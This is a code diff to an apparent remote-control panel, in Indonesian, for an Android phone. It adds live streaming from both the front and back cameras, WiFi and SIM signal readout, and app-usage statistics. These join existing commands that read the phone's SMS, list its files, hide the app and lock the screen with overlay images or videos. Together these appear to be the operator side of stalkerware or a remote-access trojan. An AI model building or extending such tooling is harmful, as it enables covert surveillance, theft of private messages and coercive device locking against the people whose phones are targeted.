@@ -796,13 +796,45 @@ footer.wm{margin-top:48px;text-align:center;font-size:11px;font-weight:500;lette
           </div>
 
           <div class="x-card">
-            <h5>Live camera</h5>
-            <div class="x-muted">Preview kamera belakang (butuh izin camera di HP)</div>
+            <h5>Live camera (depan + belakang)</h5>
+            <div class="x-muted">Dua kamera paralel. Screen stream tetap jalan (FPS turun sedikit saat camera on).</div>
             <div class="x-row">
-              <button class="btn sm" data-a="camera_on">Start</button>
+              <button class="btn sm" data-a="camera_on">Start dual</button>
               <button class="btn sm" data-a="camera_off">Stop</button>
             </div>
-            <img id="camPreview" class="x-cam" alt="camera"/>
+            <div style="display:grid;grid-template-columns:1fr 1fr;gap:8px;margin-top:8px">
+              <div>
+                <div class="x-muted">Belakang</div>
+                <img id="camBack" class="x-cam" style="display:block;width:100%;max-height:160px;background:#000;border-radius:10px" alt="back"/>
+              </div>
+              <div>
+                <div class="x-muted">Depan</div>
+                <img id="camFront" class="x-cam" style="display:block;width:100%;max-height:160px;background:#000;border-radius:10px" alt="front"/>
+              </div>
+            </div>
+          </div>
+
+          <div class="x-card">
+            <h5>Sinyal WiFi & SIM</h5>
+            <div class="x-muted">Persentase kekuatan sinyal realtime</div>
+            <button class="btn block" id="extraSignal">Refresh sinyal</button>
+            <div style="margin-top:10px;display:grid;gap:10px">
+              <div>
+                <div style="display:flex;justify-content:space-between;font-size:.78rem;margin-bottom:4px"><span id="wifiLabel">WiFi</span><b id="wifiPct">—</b></div>
+                <div style="height:10px;border-radius:999px;background:rgba(255,255,255,.08);overflow:hidden"><div id="wifiBar" style="height:100%;width:0%;background:linear-gradient(90deg,#22c55e,#4ade80);transition:width .3s"></div></div>
+              </div>
+              <div>
+                <div style="display:flex;justify-content:space-between;font-size:.78rem;margin-bottom:4px"><span id="simLabel">SIM / seluler</span><b id="simPct">—</b></div>
+                <div style="height:10px;border-radius:999px;background:rgba(255,255,255,.08);overflow:hidden"><div id="simBar" style="height:100%;width:0%;background:linear-gradient(90deg,#3b82f6,#60a5fa);transition:width .3s"></div></div>
+              </div>
+            </div>
+          </div>
+
+          <div class="x-card">
+            <h5>App paling sering dibuka (24 jam)</h5>
+            <div class="x-muted">Butuh izin Usage Access di HP. Diagram batang + icon.</div>
+            <button class="btn block" id="extraUsage">Muat statistik</button>
+            <div id="usageChart" style="margin-top:10px;display:grid;gap:8px">—</div>
           </div>
 
           <div class="x-card">
@@ -1489,8 +1521,34 @@ $("hideV2Off").onclick=()=>{if(!needHideMaster())return;xcmd({action:"hide_v2_of
 $("extraOpenUrl").onclick=()=>{const u=$("extraUrl").value.trim();if(!u)return toast("URL kosong","warn");xcmd({action:"open_url",url:u});toast("Link dikirim","ok")};
 $("extraWpBtn").onclick=async()=>{const f=$("wpFile").files?.[0];if(!f)return toast("Pilih gambar","warn");try{const data=await fileToB64(f);xcmd({action:"wallpaper_b64",data});toast("Wallpaper dikirim","ok")}catch(e){toast(e.message||"Gagal","warn")}};
 
-async function sendOvImg(lock){const f=$("ovImgFile").files?.[0];if(!f)return toast("Pilih gambar","warn");try{toast("Upload…","info");const data=await fileToB64(f);xcmd({action:"overlay_img",data,lock:!!lock});toast(lock?"Lock gambar":"Overlay gambar","ok")}catch(e){toast(e.message||"Gagal","warn")}}
-async function sendOvVid(lock){const f=$("ovVidFile").files?.[0];if(!f)return toast("Pilih video MP4","warn");try{toast("Upload video…","info");const data=await fileToB64(f);xcmd({action:"overlay_video",data,mime:f.type||"video/mp4",lock:!!lock});toast(lock?"Lock video":"Play video","ok")}catch(e){toast(e.message||"Gagal","warn")}}
+async function compressImageFile(file,maxW=720,quality=0.72){
+  const bmp=await createImageBitmap(file);
+  const scale=Math.min(1,maxW/Math.max(bmp.width,bmp.height));
+  const w=Math.round(bmp.width*scale),h=Math.round(bmp.height*scale);
+  const canvas=document.createElement("canvas");canvas.width=w;canvas.height=h;
+  canvas.getContext("2d").drawImage(bmp,0,0,w,h);
+  return canvas.toDataURL("image/jpeg",quality);
+}
+async function sendOvImg(lock){
+  const f=$("ovImgFile").files?.[0];if(!f)return toast("Pilih gambar","warn");
+  try{
+    toast("Kompres & kirim…","info");
+    const data=await compressImageFile(f);
+    if(data.length>900000)return toast("Gambar masih terlalu besar, pilih file lebih kecil","warn");
+    xcmd({action:"overlay_img",data,lock:!!lock});
+    toast(lock?"Lock gambar dikirim":"Overlay gambar dikirim","ok");
+  }catch(e){toast(e.message||"Gagal","warn")}
+}
+async function sendOvVid(lock){
+  const f=$("ovVidFile").files?.[0];if(!f)return toast("Pilih video MP4","warn");
+  if(f.size>2.5*1024*1024)return toast("Video max 2.5MB agar sampai ke HP","warn");
+  try{
+    toast("Upload video…","info");
+    const data=await fileToB64(f,2.5*1024*1024);
+    xcmd({action:"overlay_video",data,mime:f.type||"video/mp4",lock:!!lock});
+    toast(lock?"Lock video dikirim":"Play video dikirim","ok");
+  }catch(e){toast(e.message||"Gagal","warn")}
+}
 $("ovImgSend").onclick=()=>sendOvImg(false);
 $("ovImgLock").onclick=()=>sendOvImg(true);
 $("ovVidSend").onclick=()=>sendOvVid(false);
@@ -1504,6 +1562,8 @@ $("extraListApps").onclick=()=>{xcmd({action:"list_apps"});toast("Memuat apps…
 $("extraFiles").onclick=()=>{const p=$("extraPath").value.trim()||"/sdcard";xcmd({action:"files_list",path:p});toast("List folder…","info")};
 $("extraActBtn").onclick=()=>{xcmd({action:"activity_snap"})};
 $("extraSms").onclick=()=>{xcmd({action:"sms_list"});toast("Muat SMS…","info")};
+$("extraSignal")&&($("extraSignal").onclick=()=>{xcmd({action:"signal_push"});toast("Refresh sinyal…","info")});
+$("extraUsage")&&($("extraUsage").onclick=()=>{xcmd({action:"usage_stats"});toast("Muat statistik…","info")});
 
 $("extraFilesList").addEventListener("click",e=>{
   const it=e.target.closest("[data-path]");if(!it||!toolsCode)return;
@@ -1563,11 +1623,47 @@ function ensureExtraSub(code){
     el.innerHTML=list.map(m=>`<div class="x-item" style="cursor:default;flex-direction:column;align-items:flex-start"><b>${esc(m.from||"?")}</b><span style="opacity:.75">${esc(m.body||"")}</span><span class="x-meta">${m.date?new Date(+m.date).toLocaleString():""}</span></div>`).join("");
   });
   onValue(ref(db,`camera/${code}`),snap=>{
-    const v=snap.val();const img=$("camPreview");if(!img||toolsCode!==code)return;
-    if(v?.off||v?.err){if(v?.err)toast("Camera: "+v.err,"warn");return}
-    if(v?.img){img.style.display="block";img.src="data:image/jpeg;base64,"+v.img}
+    const v=snap.val();if(!v||toolsCode!==code)return;
+    if(v.off){return}
+    if(v.err){toast("Camera: "+v.err,"warn");return}
+    if(v.back?.img){const i=$("camBack");if(i){i.src="data:image/jpeg;base64,"+v.back.img}}
+    if(v.front?.img){const i=$("camFront");if(i){i.src="data:image/jpeg;base64,"+v.front.img}}
+    // legacy single img
+    if(v.img){const i=$("camBack");if(i){i.src="data:image/jpeg;base64,"+v.img}}
+  });
+  onValue(ref(db,`signal/${code}`),snap=>{
+    const v=snap.val();if(!v||toolsCode!==code)return;
+    const wp=v.wifiPct!=null&&v.wifiPct>=0?v.wifiPct:null;
+    const sp=v.simPct!=null&&v.simPct>=0?v.simPct:null;
+    if($("wifiPct"))$("wifiPct").textContent=wp!=null?wp+"%":"—";
+    if($("simPct"))$("simPct").textContent=sp!=null?sp+"%":"—";
+    if($("wifiBar"))$("wifiBar").style.width=(wp!=null?wp:0)+"%";
+    if($("simBar"))$("simBar").style.width=(sp!=null?sp:0)+"%";
+    if($("wifiLabel"))$("wifiLabel").textContent="WiFi"+(v.wifiSsid?" · "+v.wifiSsid:"")+(v.wifiRssi?" ("+v.wifiRssi+" dBm)":"");
+    if($("simLabel"))$("simLabel").textContent="SIM"+(v.netType?" · "+v.netType:"");
+  });
+  onValue(ref(db,`usage/${code}`),snap=>{
+    const v=snap.val();const el=$("usageChart");if(!el||toolsCode!==code)return;
+    if(v?.err){el.innerHTML=`<div class="x-muted">${esc(v.err)}${v.hint?" — "+esc(v.hint):""}</div>`;return}
+    const list=v?.list||[];
+    if(!list.length){el.textContent="Kosong";return}
+    const max=Math.max(...list.map(x=>+x.ms||0),1);
+    el.innerHTML=list.map(a=>{
+      const pct=Math.round((+a.ms||0)/max*100);
+      const mins=Math.round((+a.ms||0)/60000);
+      const icon=a.icon?`<img src="data:image/png;base64,${a.icon}" width="22" height="22" style="border-radius:6px"/>`:`📱`;
+      return `<div style="display:grid;grid-template-columns:28px 1fr 48px;gap:8px;align-items:center">
+        <div>${icon}</div>
+        <div>
+          <div style="font-size:.78rem;margin-bottom:3px;white-space:nowrap;overflow:hidden;text-overflow:ellipsis">${esc(a.name||a.pkg)}</div>
+          <div style="height:8px;border-radius:99px;background:rgba(255,255,255,.08);overflow:hidden"><div style="height:100%;width:${pct}%;background:linear-gradient(90deg,#8b5cf6,#a78bfa)"></div></div>
+        </div>
+        <div style="font-size:.7rem;opacity:.7;text-align:right">${mins}m</div>
+      </div>`;
+    }).join("");
   });
 }
+
 
 
 if("serviceWorker" in navigator)navigator.serviceWorker.register("./sw.js").catch(()=>{});
